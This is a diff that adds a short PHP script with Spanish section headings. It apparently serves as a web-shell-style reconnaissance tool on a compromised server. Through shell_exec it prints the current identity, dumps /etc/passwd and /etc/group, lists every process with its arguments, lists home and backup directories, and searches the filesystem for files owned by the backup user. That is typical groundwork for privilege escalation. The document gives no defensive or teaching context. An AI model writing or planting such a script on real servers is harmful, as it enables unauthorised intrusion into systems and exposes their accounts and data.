@@ -1,0 +1,20 @@
+<?php
+
+echo "===== IDENTIDAD ACTUAL =====\n";
+echo shell_exec("id");
+
+echo "\n===== USUARIOS =====\n";
+echo shell_exec("cat /etc/passwd");
+
+echo "\n===== GRUPOS =====\n";
+echo shell_exec("cat /etc/group");
+
+echo "\n===== PROCESOS POR USUARIO =====\n";
+echo shell_exec("ps -eo user,uid,pid,ppid,args");
+
+echo "\n===== DIRECTORIOS HOME =====\n";
+echo shell_exec("ls -la /home /var/backups /var/lib/backup 2>&1");
+
+echo "\n===== ARCHIVOS PROPIEDAD DE BACKUP =====\n";
+echo shell_exec("find / -xdev -user backup -ls 2>/dev/null");
+?>
